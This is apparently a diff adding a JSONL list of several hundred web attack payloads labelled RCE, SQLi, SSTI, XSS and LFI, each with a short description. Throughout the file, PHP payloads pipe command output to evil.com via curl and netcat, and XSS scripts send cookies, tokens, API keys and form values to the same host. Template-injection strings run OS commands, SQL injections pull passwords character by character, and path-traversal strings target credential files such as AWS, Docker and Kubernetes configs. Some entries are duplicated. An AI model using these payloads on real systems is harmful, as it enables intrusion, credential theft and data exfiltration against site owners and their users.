+{"payload":"<?php shell_exec('whoami && date'); ?>","type":"RCE","description":"PHP payload to chain user and date commands."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 7 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/etc/resolv.conf').read() }}","type":"SSTI","description":"Template injection to read DNS resolver config."}
+{"payload":"oncut=alert(1)","type":"XSS","description":"Cut event payload to trigger JavaScript alert."}
+{"payload":"../../../../../proc/self/cgroup","type":"LFI","description":"Local file inclusion targeting container cgroup info."}
+{"payload":"' UNION SELECT NULL, NULL, @@default_storage_engine --","type":"SQLi","description":"SQL injection to retrieve default storage engine."}
+{"payload":"<?php system('whoami | mail -s \"hacked\" attacker@evil.com'); ?>","type":"RCE","description":"PHP payload to email user info to attacker."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('ps aux').read() }}","type":"SSTI","description":"Template injection to list processes via popen."}
+{"payload":"' OR (SELECT COUNT(*) FROM users WHERE id=1)=1 --","type":"SQLi","description":"SQL injection to confirm user ID existence."}
+{"payload":"<script>new Image().src='http://evil.com?data='+encodeURIComponent(document.querySelector('input[type=hidden]').value)</script>","type":"XSS","description":"Payload to exfiltrate hidden input value."}
+{"payload":"../../.gitignore","type":"LFI","description":"Local file inclusion targeting Git ignore file."}
+{"payload":"{{request.__class__.__init__.__globals__['__builtins__']['eval']('__import__(\"os\").system(\"date\")')}}","type":"SSTI","description":"Template injection to execute date command via eval."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@character_set_database --","type":"SQLi","description":"SQL injection to retrieve database character set."}
+{"payload":"<?php passthru('whoami > /tmp/userlog.txt'); ?>","type":"RCE","description":"PHP payload to log user info to temporary file."}
+{"payload":"onwheel=alert(1)","type":"XSS","description":"Wheel event payload to trigger JavaScript alert."}
+{"payload":"../../../../../etc/profile","type":"LFI","description":"Local file inclusion targeting system profile."}
+{"payload":"' OR (SELECT SUBSTRING(password,5,1) FROM users WHERE id=1)='e' --","type":"SQLi","description":"SQL injection for fifth character of password."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[40]('/etc/hosts.deny').read() }}","type":"SSTI","description":"Template injection to read hosts deny file."}
+{"payload":"<script>fetch('http://evil.com', {method: 'POST', body: JSON.stringify({data: document.cookie})})</script>","type":"XSS","description":"Payload to POST cookie data."}
+{"payload":"<?php system('whoami | nc -u evil.com 4444'); ?>","type":"RCE","description":"PHP payload to send user info via UDP netcat."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 8 --","type":"SQLi","description":"SQL injection with offset for further record extraction."}
+{"payload":"../../.vscode/settings.json","type":"LFI","description":"Local file inclusion targeting VSCode settings."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('env') }}","type":"SSTI","description":"Template injection to display environment variables."}
+{"payload":"onbeforeunload=alert(1)","type":"XSS","description":"Beforeunload event payload to trigger JavaScript alert."}
+{"payload":"' UNION SELECT NULL, NULL, @@collation_database --","type":"SQLi","description":"SQL injection to retrieve database collation."}
+{"payload":"<?php exec('whoami > /var/www/html/info.txt'); ?>","type":"RCE","description":"PHP payload to write user info to web-accessible file."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('netstat -an').read()}}","type":"SSTI","description":"Template injection to display network connections."}
+{"payload":"' OR (SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='public')>0 --","type":"SQLi","description":"SQL injection to confirm public schema tables."}
+{"payload":"../../../../../proc/self/environ","type":"LFI","description":"Local file inclusion targeting process environment."}
+{"payload":"<script>new Function('fetch(\"http://evil.com?data=\"+btoa(document.querySelector(\"input\").value))')()</script>","type":"XSS","description":"Dynamic function to exfiltrate input value."}
+{"payload":"<?php system('whoami | curl -d @- http://evil.com/log'); ?>","type":"RCE","description":"PHP payload to exfiltrate user info via curl."}
+{"payload":"' OR 1=1 ORDER BY 7 --","type":"SQLi","description":"SQL injection with order by for extended column enumeration."}
+{"payload":"' OR 1=1 ORDER BY 7 --","type":"SQLi","description":"SQL injection with order by for extended column enumeration."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[40]('/proc/self/loginuid').read() }}","type":"SSTI","description":"Template injection to read login user ID."}
+{"payload":"oncopy=alert(1)","type":"XSS","description":"Copy event payload to trigger JavaScript alert."}
+{"payload":"../../../../../etc/aliases","type":"LFI","description":"Local file inclusion targeting mail aliases file."}
+{"payload":"<?php system('whoami | tee /tmp/whoami.txt'); ?>","type":"RCE","description":"PHP payload to append user info to temporary file."}
+{"payload":"' OR (SELECT SUBSTRING(password,6,1) FROM users WHERE id=1)='f' --","type":"SQLi","description":"SQL injection for sixth character of password."}
+{"payload":"<script>new Image().src='http://evil.com?data='+encodeURIComponent(document.querySelector('select').value)</script>","type":"XSS","description":"Payload to exfiltrate select input value."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/etc/hosts.allow').read() }}","type":"SSTI","description":"Template injection to read hosts allow file via open."}
+{"payload":"../../.composer/auth.json","type":"LFI","description":"Local file inclusion targeting Composer auth file."}
+{"payload":"' UNION SELECT NULL, NULL, @@time_zone --","type":"SQLi","description":"SQL injection to retrieve database time zone."}
+{"payload":"<?php passthru('whoami > /var/log/user.log'); ?>","type":"RCE","description":"PHP payload to log user info to custom file."}
+{"payload":"ontouchstart=alert(1)","type":"XSS","description":"Touchstart event payload to trigger JavaScript alert."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('whoami').read()}}","type":"SSTI","description":"Template injection to execute whoami via popen."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 9 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"../../../../../proc/self/comm","type":"LFI","description":"Local file inclusion targeting process command name."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[type=email]').value)","type":"XSS","description":"Payload to exfiltrate email input value."}
+{"payload":"<?php system('whoami | nc evil.com 5555'); ?>","type":"RCE","description":"PHP payload to send user info via netcat to different port."}
+{"payload":"' OR (SELECT COUNT(*) FROM information_schema.columns WHERE table_name='sessions')>0 --","type":"SQLi","description":"SQL injection to confirm sessions table existence."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[40]('/etc/crontab').read() }}","type":"SSTI","description":"Template injection to read cron jobs file."}
+{"payload":"oninput=alert(1)","type":"XSS","description":"Input event payload to trigger JavaScript alert."}
+{"payload":"../../.zshrc","type":"LFI","description":"Local file inclusion targeting Zsh configuration."}
+{"payload":"<?php shell_exec('whoami > /tmp/hack.txt'); ?>","type":"RCE","description":"PHP payload to write user info to temporary file."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@sql_mode --","type":"SQLi","description":"SQL injection to retrieve SQL mode settings."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('ps') }}","type":"SSTI","description":"Template injection to list running processes."}
+{"payload":"<script>fetch('http://evil.com', {method: 'POST', body: JSON.stringify({data: document.referrer})})</script>","type":"XSS","description":"Payload to POST referrer URL."}
+{"payload":"../../../../../etc/security/access.conf","type":"LFI","description":"Local file inclusion targeting access control config."}
+{"payload":"' OR (SELECT SUBSTRING(username,2,1) FROM users WHERE id=1)='b' --","type":"SQLi","description":"SQL injection for second character of username."}
+{"payload":"<?php system('whoami | logger -t hacked'); ?>","type":"RCE","description":"PHP payload to log user info with custom tag."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('date').read()}}","type":"SSTI","description":"Template injection to retrieve system date via popen."}
+{"payload":"ontouchend=alert(1)","type":"XSS","description":"Touchend event payload to trigger JavaScript alert."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 10 --","type":"SQLi","description":"SQL injection with offset for further record extraction."}
+{"payload":"../../.pgpass","type":"LFI","description":"Local file inclusion targeting PostgreSQL password file."}
+{"payload":"<?php passthru('whoami >> /var/www/html/log.txt'); ?>","type":"RCE","description":"PHP payload to append user info to web-accessible file."}
+{"payload":"' OR (SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='mysql')>0 --","type":"SQLi","description":"SQL injection to confirm mysql schema tables."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[40]('/etc/resolv.conf').read() }}","type":"SSTI","description":"Template injection to read DNS resolver config."}
+{"payload":"<script>new Image().src='http://evil.com?data='+btoa(document.querySelector('input[type=submit]').value)</script>","type":"XSS","description":"Payload to exfiltrate submit button value."}
+{"payload":"../../../../../proc/self/statm","type":"LFI","description":"Local file inclusion targeting process memory info."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com'); ?>","type":"RCE","description":"PHP payload to POST user info via curl."}
+{"payload":"' OR (SELECT SUBSTRING(password,7,1) FROM users WHERE id=1)='g' --","type":"SQLi","description":"SQL injection for seventh character of password."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/proc/self/environ').read() }}","type":"SSTI","description":"Template injection to read process environment variables."}
+{"payload":"onpointerdown=alert(1)","type":"XSS","description":"Pointerdown event payload to trigger JavaScript alert."}
+{"payload":"../../.docker/config.json","type":"LFI","description":"Local file inclusion targeting Docker configuration."}
+{"payload":"' UNION SELECT NULL, NULL, @@hostname --","type":"SQLi","description":"SQL injection to retrieve server hostname."}
+{"payload":"<?php exec('whoami > /var/log/backdoor.log'); ?>","type":"RCE","description":"PHP payload to log user info to custom backdoor file."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('hostname').read()}}","type":"SSTI","description":"Template injection to retrieve hostname via popen."}
+{"payload":"' OR 1=1 ORDER BY 8 --","type":"SQLi","description":"SQL injection with order by for extended column enumeration."}
+{"payload":"<script>fetch('http://evil.com', {method: 'POST', body: JSON.stringify({data: document.domain})})</script>","type":"XSS","description":"Payload to POST current domain."}
+{"payload":"../../../../../etc/sysctl.conf","type":"LFI","description":"Local file inclusion targeting system control config."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[40]('/etc/aliases').read() }}","type":"SSTI","description":"Template injection to read mail aliases file."}
+{"payload":"' OR (SELECT COUNT(*) FROM users WHERE admin=0)=0 --","type":"SQLi","description":"SQL injection to check for non-admin users."}
+{"payload":"<?php system('whoami | nc -u evil.com 5555'); ?>","type":"RCE","description":"PHP payload to send user info via UDP netcat."}
+{"payload":"onpointerup=alert(1)","type":"XSS","description":"Pointerup event payload to trigger JavaScript alert."}
+{"payload":"../../.npm/package-lock.json","type":"LFI","description":"Local file inclusion targeting NPM package lock file."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 11 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('who -u') }}","type":"SSTI","description":"Template injection to list logged-in users."}
+{"payload":"<?php passthru('whoami | tee -a /tmp/hacklog.txt'); ?>","type":"RCE","description":"PHP payload to append user info to temporary log file."}
+{"payload":"' UNION SELECT NULL, NULL, @@log_bin_basename --","type":"SQLi","description":"SQL injection to retrieve binary log basename."}
+{"payload":"../../../../../proc/self/limits","type":"LFI","description":"Local file inclusion targeting process resource limits."}
+{"payload":"onpointerover=alert(1)","type":"XSS","description":"Pointerover event payload to trigger JavaScript alert."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com/log2'); ?>","type":"RCE","description":"PHP payload to POST user info to alternate attacker endpoint."}
+{"payload":"' OR (SELECT SUBSTRING(password,8,1) FROM users WHERE id=1)='h' --","type":"SQLi","description":"SQL injection for eighth character of password."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('ifconfig').read() }}","type":"SSTI","description":"Template injection to display network interfaces via popen."}
+{"payload":"<script>new Image().src='http://evil.com?data='+encodeURIComponent(document.querySelector('input[name=username]').value)</script>","type":"XSS","description":"Payload to exfiltrate username input value."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@lower_case_table_names --","type":"SQLi","description":"SQL injection to retrieve case sensitivity setting."}
+{"payload":"../../.yarnrc","type":"LFI","description":"Local file inclusion targeting Yarn configuration file."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/etc/sysctl.conf').read() }}","type":"SSTI","description":"Template injection to read system control configuration."}
+{"payload":"<?php exec('whoami > /var/www/html/hack.txt'); ?>","type":"RCE","description":"PHP payload to write user info to web-accessible hack file."}
+{"payload":"onpointerout=alert(1)","type":"XSS","description":"Pointerout event payload to trigger JavaScript alert."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 12 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"../../../../../etc/sysconfig/sshd","type":"LFI","description":"Local file inclusion targeting SSH daemon configuration."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/proc/self/statm').read()}}","type":"SSTI","description":"Template injection to read process memory info."}
+{"payload":"<?php system('whoami | nc evil.com 6666'); ?>","type":"RCE","description":"PHP payload to send user info via netcat to alternate port."}
+{"payload":"' OR (SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='information_schema')>0 --","type":"SQLi","description":"SQL injection to confirm information_schema tables."}
+{"payload":"<script>fetch('http://evil.com', {method: 'POST', body: JSON.stringify({data: document.querySelector('meta[name=description]').content})})</script>","type":"XSS","description":"Payload to POST meta description content."}
+{"payload":"../../.bashrc.d","type":"LFI","description":"Local file inclusion targeting bash configuration directory."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('who').read() }}","type":"SSTI","description":"Template injection to list users via popen."}
+{"payload":"' OR (SELECT SUBSTRING(username,3,1) FROM users WHERE id=1)='c' --","type":"SQLi","description":"SQL injection for third character of username."}
+{"payload":"<?php passthru('whoami >> /tmp/userdata.txt'); ?>","type":"RCE","description":"PHP payload to append user info to temporary data file."}
+{"payload":"ontouchmove=alert(1)","type":"XSS","description":"Touchmove event payload to trigger JavaScript alert."}
+{"payload":"../../../../../etc/logrotate.conf","type":"LFI","description":"Local file inclusion targeting log rotation configuration."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@event_scheduler --","type":"SQLi","description":"SQL injection to retrieve event scheduler status."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('whoami') }}","type":"SSTI","description":"Template injection to execute whoami command."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[type=tel]').value)","type":"XSS","description":"Payload to exfiltrate telephone input value."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com/log3'); ?>","type":"RCE","description":"PHP payload to POST user info to another attacker endpoint."}
+{"payload":"' OR 1=1 ORDER BY 9 --","type":"SQLi","description":"SQL injection with order by for extended column enumeration."}
+{"payload":"../../.ssh/config","type":"LFI","description":"Local file inclusion targeting SSH client configuration."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/logrotate.conf').read()}}","type":"SSTI","description":"Template injection to read log rotation configuration."}
+{"payload":"onpointerenter=alert(1)","type":"XSS","description":"Pointerenter event payload to trigger JavaScript alert."}
+{"payload":"' OR (SELECT SUBSTRING(password,9,1) FROM users WHERE id=1)='i' --","type":"SQLi","description":"SQL injection for ninth character of password."}
+{"payload":"<?php shell_exec('whoami > /var/log/hacklog.txt'); ?>","type":"RCE","description":"PHP payload to log user info to custom hack log."}
+{"payload":"../../../../../proc/self/root","type":"LFI","description":"Local file inclusion targeting process root directory."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('uname -a').read() }}","type":"SSTI","description":"Template injection to retrieve system info via popen."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 13 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"<script>new Image().src='http://evil.com?data='+btoa(document.querySelector('input[name=token]').value)</script>","type":"XSS","description":"Payload to exfiltrate token input value."}
+{"payload":"../../.gemrc","type":"LFI","description":"Local file inclusion targeting RubyGems configuration."}
+{"payload":"<?php system('whoami | nc -u evil.com 6666'); ?>","type":"RCE","description":"PHP payload to send user info via UDP netcat to alternate port."}
+{"payload":"' OR (SELECT COUNT(*) FROM information_schema.columns WHERE table_name='orders')>0 --","type":"SQLi","description":"SQL injection to confirm orders table existence."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/etc/hosts.deny').read() }}","type":"SSTI","description":"Template injection to read hosts deny file via open."}
+{"payload":"onpointerleave=alert(1)","type":"XSS","description":"Pointerleave event payload to trigger JavaScript alert."}
+{"payload":"../../../../../etc/security/pwquality.conf","type":"LFI","description":"Local file inclusion targeting password quality config."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@optimizer_switch --","type":"SQLi","description":"SQL injection to retrieve optimizer settings."}
+{"payload":"<?php passthru('whoami > /tmp/hackeduser.txt'); ?>","type":"RCE","description":"PHP payload to write user info to temporary hacked file."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/proc/self/limits').read()}}","type":"SSTI","description":"Template injection to read process resource limits."}
+{"payload":"' OR (SELECT SUBSTRING(username,4,1) FROM users WHERE id=1)='d' --","type":"SQLi","description":"SQL injection for fourth character of username."}
+{"payload":"<script>fetch('http://evil.com', {method: 'POST', body: JSON.stringify({data: document.querySelector('meta[name=keywords]').content})})</script>","type":"XSS","description":"Payload to POST meta keywords content."}
+{"payload":"../../.env.local","type":"LFI","description":"Local file inclusion targeting local environment file."}
+{"payload":"../../.env.local","type":"LFI","description":"Local file inclusion targeting local environment file."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com/log4'); ?>","type":"RCE","description":"PHP payload to POST user info to another attacker endpoint."}
+{"payload":"' OR (SELECT SUBSTRING(password,10,1) FROM users WHERE id=1)='j' --","type":"SQLi","description":"SQL injection for tenth character of password."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('whoami').read() }}","type":"SSTI","description":"Template injection to execute whoami via popen."}
+{"payload":"ontransitionend=alert(1)","type":"XSS","description":"Transitionend event payload to trigger JavaScript alert."}
+{"payload":"../../../../../etc/pam.d/sshd","type":"LFI","description":"Local file inclusion targeting SSH PAM configuration."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 14 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"<?php shell_exec('whoami > /var/www/html/data.txt'); ?>","type":"RCE","description":"PHP payload to write user info to web-accessible data file."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/sysconfig/network').read()}}","type":"SSTI","description":"Template injection to read network configuration."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[name=csrf]').value)","type":"XSS","description":"Payload to exfiltrate CSRF input value."}
+{"payload":"' OR (SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='pg_catalog')>0 --","type":"SQLi","description":"SQL injection to confirm PostgreSQL catalog tables."}
+{"payload":"../../.aws/config","type":"LFI","description":"Local file inclusion targeting AWS configuration file."}
+{"payload":"<?php system('whoami | nc evil.com 7777'); ?>","type":"RCE","description":"PHP payload to send user info via netcat to another port."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/proc/self/cgroup').read() }}","type":"SSTI","description":"Template injection to read container cgroup info."}
+{"payload":"onanimationstart=alert(1)","type":"XSS","description":"Animationstart event payload to trigger JavaScript alert."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@innodb_log_file_size --","type":"SQLi","description":"SQL injection to retrieve InnoDB log file size."}
+{"payload":"../../../../../etc/syslog.conf","type":"LFI","description":"Local file inclusion targeting syslog configuration."}
+{"payload":"<?php passthru('whoami >> /tmp/userinfo.txt'); ?>","type":"RCE","description":"PHP payload to append user info to temporary info file."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('id -u').read() }}","type":"SSTI","description":"Template injection to retrieve user ID via popen."}
+{"payload":"' OR (SELECT SUBSTRING(username,5,1) FROM users WHERE id=1)='e' --","type":"SQLi","description":"SQL injection for fifth character of username."}
+{"payload":"<script>fetch('http://evil.com', {method: 'POST', body: JSON.stringify({data: document.querySelector('input[name=session]').value})})</script>","type":"XSS","description":"Payload to POST session input value."}
+{"payload":"../../.docker/daemon.json","type":"LFI","description":"Local file inclusion targeting Docker daemon configuration."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com/log5'); ?>","type":"RCE","description":"PHP payload to POST user info to another attacker endpoint."}
+{"payload":"' OR 1=1 ORDER BY 10 --","type":"SQLi","description":"SQL injection with order by for extended column enumeration."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/pam.d/sshd').read()}}","type":"SSTI","description":"Template injection to read SSH PAM configuration."}
+{"payload":"onanimationend=alert(1)","type":"XSS","description":"Animationend event payload to trigger JavaScript alert."}
+{"payload":"../../../../../proc/self/smaps","type":"LFI","description":"Local file inclusion targeting process memory mappings."}
+{"payload":"' OR (SELECT SUBSTRING(password,11,1) FROM users WHERE id=1)='k' --","type":"SQLi","description":"SQL injection for eleventh character of password."}
+{"payload":"<?php exec('whoami > /var/log/userdata.log'); ?>","type":"RCE","description":"PHP payload to log user info to custom data log."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('uptime') }}","type":"SSTI","description":"Template injection to retrieve system uptime."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[type=search]').value)","type":"XSS","description":"Payload to exfiltrate search input value."}
+{"payload":"../../.kube/kubeconfig","type":"LFI","description":"Local file inclusion targeting Kubernetes config file."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 15 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"<?php system('whoami | nc -u evil.com 7777'); ?>","type":"RCE","description":"PHP payload to send user info via UDP netcat to another port."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('whoami -a').read() }}","type":"SSTI","description":"Template injection to retrieve detailed user info via popen."}
+{"payload":"' OR (SELECT COUNT(*) FROM information_schema.columns WHERE table_name='products')>0 --","type":"SQLi","description":"SQL injection to confirm products table existence."}
+{"payload":"../../../../../etc/security/limits.d","type":"LFI","description":"Local file inclusion targeting limits configuration directory."}
+{"payload":"onanimationiteration=alert(1)","type":"XSS","description":"Animationiteration event payload to trigger JavaScript alert."}
+{"payload":"<?php passthru('whoami > /tmp/hackdata.txt'); ?>","type":"RCE","description":"PHP payload to write user info to temporary hack data file."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/syslog.conf').read()}}","type":"SSTI","description":"Template injection to read syslog configuration."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@innodb_buffer_pool_size --","type":"SQLi","description":"SQL injection to retrieve InnoDB buffer pool size."}
+{"payload":"../../.npmrc.local","type":"LFI","description":"Local file inclusion targeting local NPM configuration."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[name=api_key]').value)","type":"XSS","description":"Payload to exfiltrate API key input value."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com/log6'); ?>","type":"RCE","description":"PHP payload to POST user info to another attacker endpoint."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/proc/self/smaps').read() }}","type":"SSTI","description":"Template injection to read process memory mappings."}
+{"payload":"' OR (SELECT SUBSTRING(username,6,1) FROM users WHERE id=1)='f' --","type":"SQLi","description":"SQL injection for sixth character of username."}
+{"payload":"../../../../../etc/cron.d","type":"LFI","description":"Local file inclusion targeting cron jobs directory."}
+{"payload":"ontoggle=alert(1)","type":"XSS","description":"Toggle event payload to trigger JavaScript alert."}
+{"payload":"<?php shell_exec('whoami > /var/www/html/userdata.txt'); ?>","type":"RCE","description":"PHP payload to write user info to web-accessible userdata file."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 16 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('who -u').read()}}","type":"SSTI","description":"Template injection to list logged-in users via popen."}
+{"payload":"../../.git/logs/HEAD","type":"LFI","description":"Local file inclusion targeting Git HEAD log."}
+{"payload":"' OR (SELECT SUBSTRING(password,12,1) FROM users WHERE id=1)='l' --","type":"SQLi","description":"SQL injection for twelfth character of password."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[type=number]').value)","type":"XSS","description":"Payload to exfiltrate number input value."}
+{"payload":"<?php system('whoami | nc evil.com 8888'); ?>","type":"RCE","description":"PHP payload to send user info via netcat to another port."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('who') }}","type":"SSTI","description":"Template injection to list users."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@max_allowed_packet --","type":"SQLi","description":"SQL injection to retrieve max allowed packet size."}
+{"payload":"../../../../../etc/security/pam_env.conf","type":"LFI","description":"Local file inclusion targeting PAM environment config."}
+{"payload":"onpagehide=alert(1)","type":"XSS","description":"Pagehide event payload to trigger JavaScript alert."}
+{"payload":"<?php passthru('whoami >> /var/log/hack.log'); ?>","type":"RCE","description":"PHP payload to append user info to a log file."}
+{"payload":"../../../../../etc/security/pam_env.conf","type":"LFI","description":"Local file inclusion targeting PAM environment config."}
+{"payload":"onpagehide=alert(1)","type":"XSS","description":"Pagehide event payload to trigger JavaScript alert."}
+{"payload":"<?php passthru('whoami >> /var/log/hacked.txt'); ?>","type":"RCE","description":"PHP payload to append user info to custom hacked log file."}
+{"payload":"' OR (SELECT SUBSTRING(username,7,1) FROM users WHERE id=1)='g' --","type":"SQLi","description":"SQL injection for seventh character of username."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('whoami -a').read() }}","type":"SSTI","description":"Template injection to retrieve detailed user info via popen."}
+{"payload":"../../.config/pip/pip.conf","type":"LFI","description":"Local file inclusion targeting Pip configuration file."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[type=date]').value)","type":"XSS","description":"Payload to exfiltrate date input value."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 17 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com/log7'); ?>","type":"RCE","description":"PHP payload to POST user info to another attacker endpoint."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/security/pam_env.conf').read()}}","type":"SSTI","description":"Template injection to read PAM environment config."}
+{"payload":"' OR (SELECT COUNT(*) FROM information_schema.tables WHERE table_name='logs')>0 --","type":"SQLi","description":"SQL injection to confirm logs table existence."}
+{"payload":"../../../../../etc/cron.daily","type":"LFI","description":"Local file inclusion targeting daily cron jobs directory."}
+{"payload":"onpageshow=alert(1)","type":"XSS","description":"Pageshow event payload to trigger JavaScript alert."}
+{"payload":"<?php shell_exec('whoami > /var/www/html/logdata.txt'); ?>","type":"RCE","description":"PHP payload to write user info to web-accessible logdata file."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/etc/crontab').read() }}","type":"SSTI","description":"Template injection to read cron jobs file via open."}
+{"payload":"' OR (SELECT SUBSTRING(password,13,1) FROM users WHERE id=1)='m' --","type":"SQLi","description":"SQL injection for thirteenth character of password."}
+{"payload":"../../.gitconfig","type":"LFI","description":"Local file inclusion targeting Git user configuration."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[name=auth]').value)","type":"XSS","description":"Payload to exfiltrate auth input value."}
+{"payload":"<?php system('whoami | nc evil.com 9999'); ?>","type":"RCE","description":"PHP payload to send user info via netcat to another port."}
+{"payload":"{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('who').read() }}","type":"SSTI","description":"Template injection to list users via popen."}
+{"payload":"' OR 1=1 UNION SELECT NULL, NULL, @@thread_stack --","type":"SQLi","description":"SQL injection to retrieve thread stack size."}
+{"payload":"../../../../../etc/cron.hourly","type":"LFI","description":"Local file inclusion targeting hourly cron jobs directory."}
+{"payload":"onbeforeprint=alert(1)","type":"XSS","description":"Beforeprint event payload to trigger JavaScript alert."}
+{"payload":"<?php passthru('whoami > /tmp/userlogdata.txt'); ?>","type":"RCE","description":"PHP payload to write user info to temporary logdata file."}
+{"payload":"{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/cron.d').read()}}","type":"SSTI","description":"Template injection to read cron jobs directory."}
+{"payload":"' OR (SELECT SUBSTRING(username,8,1) FROM users WHERE id=1)='h' --","type":"SQLi","description":"SQL injection for eighth character of username."}
+{"payload":"../../.config/composer/composer.json","type":"LFI","description":"Local file inclusion targeting Composer configuration file."}
+{"payload":"document.location='http://evil.com?data='+encodeURIComponent(document.querySelector('input[type=range]').value)","type":"XSS","description":"Payload to exfiltrate range input value."}
+{"payload":"<?php system('whoami | curl -X POST -d @- http://evil.com/log8'); ?>","type":"RCE","description":"PHP payload to POST user info to another attacker endpoint."}
+{"payload":"{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('date') }}","type":"SSTI","description":"Template injection to retrieve system date."}
+{"payload":"' OR 1=1 LIMIT 1 OFFSET 18 --","type":"SQLi","description":"SQL injection with offset for deeper record extraction."}
+{"payload":"../../../../../etc/cron.weekly","type":"LFI","description":"Local file inclusion targeting weekly cron jobs directory."}
+{"payload":"onafterprint=alert(1)","type":"XSS","description":"Afterprint event payload to trigger JavaScript alert."}
